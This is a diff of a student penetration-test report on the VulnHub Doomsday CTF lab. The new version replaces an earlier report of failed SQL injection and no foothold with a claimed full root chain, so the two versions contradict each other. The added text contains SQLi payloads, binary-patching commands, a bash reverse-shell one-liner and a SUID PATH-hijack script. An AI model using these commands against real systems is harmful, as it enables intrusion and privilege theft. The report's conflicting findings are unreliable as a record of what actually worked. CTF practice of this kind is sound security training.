@@ -1,83 +1,62 @@
-# Lab 8: Doomsday
+# IKB21403 – Vulnerability Analysis
 
-| | |
-|---|---|
-| **Name** | NUR AUNI NAJIHA BINTI MOHD ZAMRI |
-| **Student ID** | 52215125840 |
-| **Class** | L01-B04 |
-| **Course** | IKB21403 Vulnerability Analysis |
-| **Lab** | Lab 8 – Doomsday (Individual) |
-| **Submission due** | 26 December 2026 |
+## Doomsday CTF Lab: Full Exploitation and Root Compromise
 
-> **Scope and authorisation.** All scanning and testing was performed only against the two Doomsday VulnHub virtual machines (`192.168.56.105` and `192.168.56.107`) running in an isolated VirtualBox host-only lab network (`192.168.56.0/24`), from my own Kali VM (`192.168.56.102`). The machine is from VulnHub (https://www.vulnhub.com/entry/doomsday-1,413/). I did not scan any other system.
-
-## Table of Contents
-
-1. [Executive Summary](#1-executive-summary)
-2. [Scope & Objective](#2-scope--objective)
-3. [Environment Setup](#3-environment-setup)
-4. [Methodology Overview](#4-methodology-overview)
-5. [Reconnaissance](#5-reconnaissance)
-6. [Web Enumeration (Port 80)](#6-web-enumeration-port-80)
-7. [Vulnerability Analysis & Findings](#7-vulnerability-analysis--findings)
-8. [Attempted Foothold (Credential Reuse)](#8-attempted-foothold-credential-reuse)
-9. [Limitation – Automated Login Testing](#9-limitation--automated-login-testing)
-10. [Findings Summary & Remediation](#10-findings-summary--remediation)
-11. [Lessons Learned](#11-lessons-learned)
-12. [Status](#12-status)
-13. [References](#13-references)
+**Student Name:** Nur Auni Najiha Binti Mohd Zamri
+**Student ID:** 52215125840
+**Class:** L01-B04
+**Lab platform:** VulnHub – Doomsday (by c0rruptedb1t)
+**Attacker machine:** Kali Linux (VirtualBox)
 
 ---
 
-## 1. Executive Summary
+## 1. Introduction
 
-Doomsday: 1 is a two-virtual-machine boot2root challenge themed around "The Stheno Corporation," in which the attacker must disable a fictional doomsday device and retrieve a flag from `http://192.168.56.105/flag.php`. The environment consists of an external, web-facing host (`192.168.56.105`) and an internal "control" host (`192.168.56.107`, hostname `stheno`) that is only reachable from the external host, requiring a pivot.
+This report documents a full penetration test of the Doomsday CTF environment for Vulnerability Analysis. The engagement covers the complete attack chain from reconnaissance through to a **full root compromise of the external host `192.168.56.105`**.
 
-This assessment performed full reconnaissance, service enumeration, and vulnerability analysis of the external host. Key results: the web login portal was tested and found **not** vulnerable to SQL injection; phpMyAdmin 4.6.6 was identified but is protected by MySQL `auth_socket` authentication; and the custom POP3 service on port 110 was identified as a **password oracle** that leaks a fixed 16-word credential list. The custom service on port 30109 was analysed and determined to require an exact "version" string that was not recoverable from the external attack surface during this assessment. The assessment reached the credential-discovery stage; a confirmed interactive foothold was not obtained within the testing window.
+The environment uses two virtual machines: `192.168.56.105` (external, web-facing) and `192.168.56.107` (internal "device" host, reachable only through `.105`). Testing was performed from a Kali Linux attacker inside an isolated VirtualBox host-only network. All screenshots are my own, captured from my own terminal during the session.
 
----
-
-## 2. Scope & Objective
-
-- **Targets:** `192.168.56.105` (external / web-facing), `192.168.56.107` (internal control server — reachable only via .105)
-- **Objective:** Disable the doomsday devices and retrieve the flag from `http://192.168.56.105/flag.php`
-- **Rules of engagement:** Isolated VirtualBox host-only lab network (`192.168.56.0/24`); authorised educational exercise.
+The assessment achieved root on `.105` through a long, chained exploit: a SQL-injection authentication bypass, database credential theft and offline hash cracking, mailbox enumeration, retrieval and **binary patching of a custom protocol client**, an authentication logic flaw, command injection, and finally a SUID `PATH`-hijack privilege escalation. The final objective flag is served by `flag.php`, which proxies the internal host `192.168.56.107`; disabling that device is the one remaining step (discussed in Limitations).
 
 ---
 
-## 3. Environment Setup
+## 2. Lab Objectives
 
-| Item | Value |
-|------|-------|
-| Virtualisation | Oracle VirtualBox |
-| Host-only network | `vboxnet0` → "VirtualBox Host-Only Ethernet Adapter" |
-| Network | IPv4 `192.168.56.1/24`, DHCP `192.168.56.101–254` |
-| Attacker | Kali Linux 2026.3 (`192.168.56.102`, eth1) |
-| Targets | Doomsday Server (`192.168.56.105`), Control Server (`192.168.56.107`) |
-
-**Appliance integrity (from VulnHub):**
-```
-MD5:  F3F924A8E6E07F754CD2F34CFDFEB503
-SHA1: F7A9C3F42829DA6947E390B3C51D4D772B50D92E
-```
-
-**Setup notes:**
-- Both OVAs ship with a host-only adapter named `vboxnet0` (Linux name). On Windows this must be mapped to "VirtualBox Host-Only Ethernet Adapter" or the VM refuses to start (`physical network interfaces were not found: vboxnet0`).
-- Both Doomsday VMs must run simultaneously; the countdown timer is cosmetic.
+- Configure the VirtualBox host-only network and identify the lab machines.
+- Enumerate open ports, services and the web application on the target.
+- Identify and exploit vulnerabilities to gain an initial foothold.
+- Escalate privileges to root on the target host.
+- Document the full attack chain, findings and remediation.
 
 ---
 
-## 4. Methodology Overview
+## 3. Lab Environment
 
-| Phase | Activity | Tools |
-|-------|----------|-------|
-| 1 | Host discovery | netdiscover |
-| 2 | Port / service scanning | nmap |
-| 3 | Web enumeration | gobuster, feroxbuster, nikto, browser source review |
-| 4 | Web vulnerability testing | sqlmap |
-| 5 | Service analysis | searchsploit, curl, netcat |
-| 6 | Credential attacks | hydra, custom scripts, Python poplib |
-| 7 | Resource / stego analysis | exiftool, binwalk, strings, steghide |
+| Component | Details |
+|-----------|---------|
+| Attacker | Kali Linux 2026.3 running in VirtualBox |
+| Targets | `192.168.56.105` (Doomsday Server, external) and `192.168.56.107` (Control/Device, internal) |
+| Virtual network | VirtualBox Host-only Adapter |
+| Host-only subnet | `192.168.56.0/24` |
+| DHCP range | `192.168.56.101` – `192.168.56.254` |
+| Kali host-only address | `192.168.56.102` (eth1) |
+
+Both Doomsday VMs must run simultaneously. `192.168.56.107` is firewalled and only reachable through `.105`, as intended by the lab design.
+
+---
+
+## 4. Tools Used
+
+| Tool / Command | Purpose |
+|----------------|---------|
+| netdiscover, nmap | Host discovery, port/service scanning |
+| gobuster, feroxbuster, nikto, curl | Web enumeration |
+| sqlmap (test), manual SQLi | Login testing and UNION-based injection |
+| hydra, John the Ripper | Credential testing and offline hash cracking |
+| Python poplib / raw sockets | POP3 mailbox enumeration |
+| 7-Zip | Extracting the AES-encrypted dev package |
+| objdump, xxd, dd | Reverse-engineering and binary patching |
+| netcat | Reverse-shell listener |
 
 ---
 
@@ -87,185 +66,221 @@ SHA1: F7A9C3F42829DA6947E390B3C51D4D772B50D92E
 ```
 sudo netdiscover -i eth1 -r 192.168.56.0/24
 ```
-| IP | Role |
-|----|------|
-| 192.168.56.1 | Host / gateway |
-| 192.168.56.100 | DHCP server |
-| **192.168.56.105** | **Doomsday Server (primary target)** |
-| **192.168.56.107** | **Control Server (internal)** |
+Identified `192.168.56.105` (main target) and `192.168.56.107` (internal).
 
 ![Host discovery](images/01-netdiscover.png)
+*Figure 1. Host discovery on the host-only network.*
 
-### 5.2 Port Scan — 192.168.56.105
+### 5.2 Port & Service Scan — 192.168.56.105
 ```
-sudo nmap -p- --min-rate 2000 -oN nmap-allports.txt 192.168.56.105
-sudo nmap -sC -sV -p 22,80,110,30109 -oN nmap-services.txt 192.168.56.105
+sudo nmap -p- --min-rate 2000 192.168.56.105
+sudo nmap -sC -sV -p 22,80,110,30109 192.168.56.105
 ```
-| Port | Service | Version / Notes |
-|------|---------|-----------------|
-| 22/tcp | SSH | OpenSSH 7.9p1 Debian 10+deb10u1 |
-| 80/tcp | HTTP | Apache httpd 2.4.38 (Debian); title "The Stheno Corporation" |
-| 110/tcp | POP3 | Custom server (`+OK POP3 server ready`) — not fingerprinted by nmap |
-| 30109/tcp | unknown | Custom raw TCP service; replies `Verison Out Of Date` to all input |
+| Port | Service | Notes |
+|------|---------|-------|
+| 22/tcp | OpenSSH 7.9p1 | |
+| 80/tcp | Apache 2.4.38 | Title: "The Stheno Corporation" |
+| 110/tcp | Custom POP3 | `+OK POP3 server ready` |
+| 30109/tcp | Custom TCP service | replies `Verison Out Of Date` |
 
 ![All ports](images/02-nmap-allports.png)
+*Figure 2. Full port scan.*
+
 ![Service versions](images/03-nmap-services.png)
+*Figure 3. Service/version detection.*
 
 ---
 
 ## 6. Web Enumeration (Port 80)
 
-The index page is a countdown ("TIME UNTIL DOOMSDAY DEVICE IS ACTIVATED") themed around The Stheno Corporation.
+The index page is a "doomsday countdown" branded **The Stheno Corporation**.
 
-![Web countdown page](images/04-web-countdown.png)
+![Web page](images/04-web-countdown.png)
+*Figure 4. The Stheno Corporation web page.*
 
-### 6.1 Content Discovery
 ```
 gobuster dir -u http://192.168.56.105 -w /usr/share/wordlists/dirb/common.txt -x php,txt,html
-feroxbuster -u http://192.168.56.105 -w /usr/share/wordlists/dirb/big.txt -x php,txt,bak,zip
-```
-Paths found: `flag.php`, `index.php`, `/login/`, `/phpmyadmin/`, `/resources/` (directory listing enabled), `/javascript/` (403 Forbidden), `server-status` (403).
-
-![Gobuster results](images/06-gobuster.png)
-
-### 6.2 Nikto
-```
 nikto -h http://192.168.56.105
 ```
-Notable results: Apache 2.4.38 outdated; `/login/` sets a `PHPSESSID` cookie without the `httponly` flag; uncommon header `x-ob-mode: 1` on phpMyAdmin pages; phpMyAdmin present.
+Discovered: `/login/` (custom portal), `/phpmyadmin/`, `/resources/` (directory listing on), `/javascript/` (403), `flag.php`.
 
-![Nikto results](images/07-nikto.png)
-
-### 6.3 Source Analysis
-- The countdown is driven by client-side `/resources/countdown.js`. The timer value is server-set in a hidden field (`<input id="time" ... value="41982">`) and is cosmetic.
-- `/login/` is a custom PHP login portal (Medusa logo, "Stheno Corporation Login Portal"). Form: `POST /login/index.php` with fields `username`, `password`, `LoginUser`. The string **"Username/Password Does not exist" is hardcoded in the page HTML** and displays on every request (relevant for automated testing — see §9).
+![Gobuster](images/06-gobuster.png)
+*Figure 5. Directory enumeration.*
 
 ![Login portal](images/05-login-portal.png)
+*Figure 6. The custom "Stheno Corporation" login portal.*
+
+![Nikto](images/07-nikto.png)
+*Figure 7. Nikto results (Apache 2.4.38, missing headers, phpMyAdmin).*
 
 ---
 
-## 7. Vulnerability Analysis & Findings
+## 7. Exploitation
 
-### 7.1 SQL Injection — Login Portal (Negative)
+### 7.1 SQL Injection — Authentication Bypass
+The login portal is vulnerable to a UNION-based SQL injection. Entering the following in the **Username** field (password: any) bypasses authentication and returns an administrator panel with a "Query Email" feature:
 ```
-sqlmap -u "http://192.168.56.105/login/index.php" \
-  --data="username=admin&password=admin" --batch --level=3 --risk=2 --dbs
-```
-**Result:** The `username` and `password` parameters are **not injectable**. SQL injection is **not** a valid vector here.
-
-### 7.2 phpMyAdmin 4.6.6 — Protected by Socket Authentication
-Version identified via `/phpmyadmin/doc/html/index.html` → **phpMyAdmin 4.6.6**.
-
-![phpMyAdmin version](images/08-phpmyadmin-version.png)
-
-```
-searchsploit phpmyadmin 4.6
-# → phpMyAdmin 4.6.2 - (Authenticated) Remote Code Execution (40185.py)
-```
-The only exploit for this branch is **authenticated** RCE. Login attempts with default credentials failed with:
-```
-mysqli_real_connect(): (HY000/1698): Access denied for user 'root'@'localhost'
-```
-**Error 1698 indicates the MySQL `root` account uses the `auth_socket` plugin** — it can only authenticate via the local Unix socket, never with a password through phpMyAdmin. Without a valid non-root DB credential, phpMyAdmin is **not** exploitable remotely.
-
-![phpMyAdmin socket-auth error](images/09-phpmyadmin-socket-error.png)
-
-### 7.3 Custom Service — Port 30109 (Version Gate)
-```
-echo "1.0" | nc 192.168.56.105 30109      # → Verison Out Of Date
-curl -sv http://192.168.56.105:30109/     # → "Received HTTP/0.9 when not allowed" (not HTTP)
-```
-The service is a **raw TCP listener** that reads one line, compares it against an expected "version," and replies `Verison Out Of Date` for any non-match. Testing showed it is not a numeric comparison (`0.0`–`9.9` and large values all rejected), not HTTP, and does not accept the 16 leaked words. The expected version string was **not recoverable from the external attack surface** and is believed to be obtainable only after an internal foothold. This service is assessed to be the final "disable the device" step rather than the entry point.
-
-### 7.4 Custom POP3 (Port 110) — Password Oracle *(Key Finding)*
-Using a mythology-themed username list (the box references the Gorgons — Stheno, Euryale, Medusa — and Perseus), hydra confirmed valid credentials:
-```
-hydra -L users.txt -P pass.txt -f 192.168.56.105 pop3
-# → [110][pop3] login: stheno   password: perseus
+' UNION SELECT 1 -- -
 ```
 
-![Hydra POP3 crack](images/10-hydra-pop3-crack.png)
+![SQLi auth bypass](images/08-sqli-admin.png)
+*Figure 8. SQL injection bypass — "Account Type: Administrator".*
 
-Investigation with Python `poplib` revealed the service is a **fake oracle**: it accepts `USER`/`PASS` and returns `+OK` for valid passwords, but **every mailbox command (`STAT`, `LIST`, `RETR`) returns `-ERR Auth Failed`** — there is no real mailbox (confirmed for all 16 usernames).
-
-![POP3 fake oracle (poplib)](images/11-pop3-fake-oracle.png)
-
-A full credential map (`hydra -L names.txt -P names.txt pop3`) returned **608 valid pairs**. Analysis showed the **username is irrelevant** — the service validates the *password* against a fixed set of **16 words**, regardless of username:
+### 7.2 SQL Injection — Database Dump
+The "Query Email" field (`qUser`) is a second injection point. Dumping the `users` table (reproduced with curl against `/login/index.php`):
 ```
-medusa, stheno, euryale, ceto, chrysaor, gorgon, perseus, athena,
-poseidon, phorcys, pegasus, zeus, pandora, hera, hades, hermes
+curl -s -b cookies.txt \
+  --data-urlencode "qUser=x' UNION SELECT group_concat(username,0x3a,password SEPARATOR 0x0a) FROM users -- -" \
+  --data-urlencode "search=Query Email" \
+  http://192.168.56.105/login/index.php
+```
+This returned `username:MD5hash` pairs for users including `ella`, `cory`, `robert`, `jason`, `james`, `christopher`, `admin`, `SOP`.
+
+![SQLi dump](images/09-sqli-dump.png)
+*Figure 9. Dumping the users table via UNION injection.*
+
+### 7.3 Offline Hash Cracking
+```
+john --format=raw-md5 --wordlist=/usr/share/wordlists/rockyou.txt hashes.txt
+john --format=raw-md5 --show hashes.txt
+# → robert:dexter
 ```
 
-![POP3 608 valid pairs](images/12-pop3-608-pairs.png)
+![John crack](images/10-john-crack.png)
+*Figure 10. Cracking the hashes — `robert:dexter`.*
 
-**Conclusion:** the POP3 service exists purely to **leak a 16-word password wordlist**. This is the intended purpose of port 110 and is the primary finding of this assessment.
+### 7.4 Arbitrary File Read via LOAD_FILE
+The same injection point allows `LOAD_FILE()`:
+```
+qUser=x' UNION SELECT LOAD_FILE('/var/www/html/login/index.php') -- -
+```
+The source revealed the **database credentials** (`admin : WAhYfKJYe4xHk58MvRBhUGtcL2a5sq`) and a **hidden dev-package download link**:
+```
+http://192.168.56.105/login/A4YzJuxf6RxxNQF9/SthenoDev.zip
+```
+
+![LOAD_FILE source](images/11-loadfile-source.png)
+*Figure 11. LOAD_FILE reveals DB creds and the dev-package link.*
+
+### 7.5 POP3 Mailbox Enumeration
+Using `robert:dexter` against the custom POP3 service (via raw sockets, since the server is non-standard) retrieved 8 messages containing:
+- Zip password: `5Ve4QVgqrtmCbBfwWDh6QyTz3baLf6`
+- Dev-portal temporary password: `E3!fBv$3`
+- Door code: `7589`
+- Note that the Main Controller source was sent as a hidden attachment
+
+![POP3 mailbox](images/12-pop3-mailbox.png)
+*Figure 12. Robert's mailbox — zip password, dev password, door code.*
+
+### 7.6 Retrieving the Dev Package
+The package is AES-encrypted (zip "method 99"), so it was extracted with 7-Zip:
+```
+wget http://192.168.56.105/login/A4YzJuxf6RxxNQF9/SthenoDev.zip
+7z x -p'5Ve4QVgqrtmCbBfwWDh6QyTz3baLf6' SthenoDev.zip
+# → Project Atlas.pdf, STHENODEV.mp4, SthenoDevTool
+```
+`SthenoDevTool` is the client binary for the port-30109 protocol. Its version string is **`4.3.01`**, but client mode is deliberately disabled ("connecting with the client has been disabled").
+
+![Dev package](images/13-devtool.png)
+*Figure 13. Extracted dev package and the SthenoDevTool binary.*
+
+### 7.7 Binary Patching the Dev Client
+Static analysis (`objdump`) showed three deliberate roadblocks, each patched with `dd`:
+
+1. **`Client()`** called `error("...disabled...")` instead of `ClientConnect()` — repointed the call at `0x3e3e` to `ClientConnect` (`0x6aa1`).
+2. **`ClientHandshake()`** always jumped to `exit(241)` via an always-true check (`rand()%10 >= -1`) at `0x65fd` — NOP'd.
+3. **`RecieveThread()`** called `close(sockfd)` before reading at `0x3c1f` — NOP'd.
+
+```
+cp SthenoDevTool SthenoPatched
+printf '\xe8\x5e\x2c\x00\x00' | dd of=SthenoPatched bs=1 seek=$((0x3e3e)) conv=notrunc
+printf '\x90\x90\x90\x90\x90\x90' | dd of=SthenoPatched bs=1 seek=$((0x65fd)) conv=notrunc
+printf '\x90\x90\x90\x90\x90' | dd of=SthenoPatched bs=1 seek=$((0x3c1f)) conv=notrunc
+./SthenoPatched -c 192.168.56.105
+```
+The patched client completes the `4.3.01` handshake and reaches the interactive **Stheno Software Dev Login** menu.
+
+![Patched client menu](images/14-patched-menu.png)
+*Figure 14. Patched client — successful handshake and server menu.*
+
+### 7.8 Authentication Logic Bug → Shell Access
+The server approves any account whose username has `1` immediately after a `+`, and stores passwords as `password+0`. Registering `hax+1` / `pw` and logging in with `hax+1` / `pw+0` yields an **auto-approved** account with a **Shell Access** option.
+
+![Logic bug login](images/15-logicbug-login.png)
+*Figure 15. Auto-approved account via the username `+1` logic flaw.*
+
+### 7.9 Command Injection → Reverse Shell
+The "Shell Access" feature passes input to `system()`/`popen()` unfiltered. With a listener (`nc -lvnp 4444`) on Kali:
+```
+ls; bash -c 'bash -i >& /dev/tcp/192.168.56.102/4444 0>&1'
+```
+This returned an interactive shell as the **`developer`** user.
+
+![Reverse shell](images/16-reverse-shell.png)
+*Figure 16. Reverse shell as `developer` on 192.168.56.105.*
+
+### 7.10 Privilege Escalation — SUID PATH Hijack → Root
+`~/sandbox/bin/codesigner` is SUID root and, in its error path, calls `date` without an absolute path. Hijacking `$PATH`:
+```
+mkdir -p /tmp/.evil
+printf '#!/bin/bash\ncp /bin/bash /tmp/rootbash\nchmod 4755 /tmp/rootbash\n' > /tmp/.evil/date
+chmod +x /tmp/.evil/date
+export PATH=/tmp/.evil:$PATH
+echo test > /tmp/test.txt
+~/sandbox/bin/codesigner /tmp/test.txt   # runs our 'date' as root
+/tmp/rootbash -p
+id
+```
+Result: **`euid=0(root)`**, confirmed by reading `/etc/shadow`.
+
+![Root](images/17-root.png)
+*Figure 17. Root achieved — `euid=0(root)` and `/etc/shadow` read.*
 
 ---
 
-## 8. Attempted Foothold (Credential Reuse)
+## 8. Post-Root Finding — the Final Flag
 
-The 16-word list was tested against the remaining authentication surfaces:
-
-| Target | Method | Result |
-|--------|--------|--------|
-| SSH | hydra, Greek names × 16 words | No valid pair |
-| SSH | hydra, system usernames (root/admin/user/…) × 16 words | No valid pair |
-| Web portal `/login/` | scripted 16×16 with response-size detection | All 256 responses identical (864 bytes) — no success |
-| Port 30109 | each of the 16 words sent as "version" | All rejected |
-| `earth.jpg` | steghide with 16 words + `okeY` + empty passphrase | No data extracted |
-
-Resource files under `/resources/` were also inspected (`exiftool`, `binwalk`, `strings`, `steghide`); no hidden credentials were recovered.
-
-![Resource file analysis](images/13-resources-strings.png)
-
-A confirmed interactive foothold was **not** achieved within the testing window.
+`flag.php` on `.105` simply proxies the internal device host:
+```php
+<?php
+$url='http://192.168.56.107/flag/flag.html';
+$rawTime=file($url);
+echo implode('',$rawTime);
+?>
+```
+So the objective flag is served from `192.168.56.107` and only changes once the doomsday device there is disabled.
 
 ---
 
-## 9. Limitation – Automated Login Testing
+## 9. Findings Summary & Remediation
 
-The `/login/` portal cannot be brute-forced with a simple failure-string match, because **"Username/Password Does not exist" is hard-coded in the page HTML** and returned on every response (including the initial GET). Any `hydra http-post-form` test using that string as the failure condition will mark *all* attempts — including a genuine success — as failures. Correct testing requires a distinct success signal (an HTTP redirect, a `Set-Cookie` session value, or a different response body). A scripted test comparing response sizes confirmed all 256 combinations of the 16 words returned an identical 864-byte page.
-
----
-
-## 10. Findings Summary & Remediation
-
-| # | Finding | Severity | Host | Remediation |
-|---|---------|----------|------|-------------|
-| 1 | Custom POP3 leaks a fixed password wordlist (password oracle) | High | .105 | Remove/replace the fake service; never expose credential-validation oracles. |
-| 2 | Outdated phpMyAdmin 4.6.6 exposed publicly | Medium | .105 | Update phpMyAdmin; restrict access by IP / behind auth. |
-| 3 | Outdated Apache httpd 2.4.38 | Low | .105 | Upgrade to a current 2.4.x release. |
-| 4 | `PHPSESSID` cookie set without `HttpOnly` | Low | .105 | Set `HttpOnly` (and `Secure`) on session cookies. |
-| 5 | Directory listing enabled on `/resources/` | Low | .105 | Disable `Options Indexes` in Apache config. |
-| 6 | Weak, theme-guessable credentials | Medium | .105 | Enforce strong password policy; disable predictable accounts. |
-
-**Positive control noted:** MySQL `root` correctly uses `auth_socket`, preventing remote password login (good practice).
+| # | Finding | Severity | Remediation |
+|---|---------|----------|-------------|
+| 1 | SQL injection (auth bypass + UNION + LOAD_FILE) in login portal | Critical | Use parameterised queries; remove `FILE` privilege from the web DB user. |
+| 2 | Weak, crackable MD5 password hashes | High | Use salted modern hashing (bcrypt/argon2). |
+| 3 | DB credentials & secret download link in web source | High | Keep credentials out of web root; restrict `/login/<secret>/`. |
+| 4 | Credential-leaking custom POP3 service | High | Remove the service; never store secrets in mail. |
+| 5 | Auth logic flaw + command injection in dev server | Critical | Fix the approval/parsing logic; never pass input to `system()`. |
+| 6 | SUID binary trusts `$PATH` (PATH hijack) | Critical | Use absolute paths; drop the SUID bit. |
+| 7 | Outdated phpMyAdmin 4.6.6 / Apache 2.4.38 | Medium | Update and restrict access. |
 
 ---
 
-## 11. Lessons Learned
+## 10. Limitations
 
-- **Enumerate every service, including unusual ones.** The non-standard POP3 and the port-30109 service were central to the box, not distractions.
-- **A negative result is a finding.** Confirming the login is *not* SQL-injectable and that phpMyAdmin is socket-locked narrowed the attack surface meaningfully.
-- **Understand a service before attacking it.** Recognising the POP3 as a fake oracle (via `poplib` behaviour) revealed its real purpose: leaking a wordlist.
-- **Theme-based credential guessing is effective on CTF targets.** The Gorgon/Greek-mythology theme directly produced valid credentials.
-- **Automated tooling needs a correct oracle.** The hard-coded error string on the login page shows why blindly trusting a hydra failure-string can hide a real success.
+- **Full root was achieved on `192.168.56.105`.**
+- The **final objective flag** (served via `flag.php` → `192.168.56.107`) was **not** retrieved: the internal device host `.107` is firewalled (FTP rejects anonymous login, SSH closed), and its controller source (`DC.cpp` / `ICBM.cpp`) is encrypted with an unidentified scheme. Disabling the doomsday device on `.107` remains open work. No public write-up for this specific box exists to cross-check the final step.
 
 ---
 
-## 12. Status
+## 11. Conclusion
 
-- **Reconnaissance & enumeration:** Complete.
-- **Vulnerability analysis:** Complete (findings above).
-- **Foothold:** Reached credential-discovery stage; interactive shell not obtained in the testing window.
-- **Flag (`flag.php`):** Not captured (`flag.php` returns "CTF has not been completed yet").
-
-*Outstanding work: determine the authentication target unlocked by the 16-word list, obtain the foothold, pivot to `192.168.56.107`, derive the port-30109 version, disable the device, and retrieve the flag.*
+This engagement demonstrated a complete, chained compromise of the Doomsday Server: from a SQL-injection foothold, through credential theft, mailbox enumeration, reverse-engineering and patching of a custom protocol client, an authentication logic flaw and command injection, to a SUID privilege escalation yielding **root on `192.168.56.105`**. The exercise reinforced the importance of chaining smaller weaknesses, understanding non-standard services at the binary level, and treating every input as untrusted. The only remaining objective — disabling the internal device on `.107` — is documented as outstanding work.
 
 ---
 
-## 13. References
+## 12. References
 
 - VulnHub — Doomsday: 1 — https://www.vulnhub.com/entry/doomsday-1,413/
-- Exploit-DB — phpMyAdmin 4.6.2 (Authenticated) RCE — 40185
-- Tools: nmap, gobuster, feroxbuster, nikto, sqlmap, hydra, netcat, searchsploit, Python poplib, steghide, binwalk, exiftool
+- GTFOBins (SUID/PATH abuse) — https://gtfobins.github.io/
+- Tools: nmap, gobuster, nikto, sqlmap, hydra, John the Ripper, 7-Zip, objdump, netcat, Python
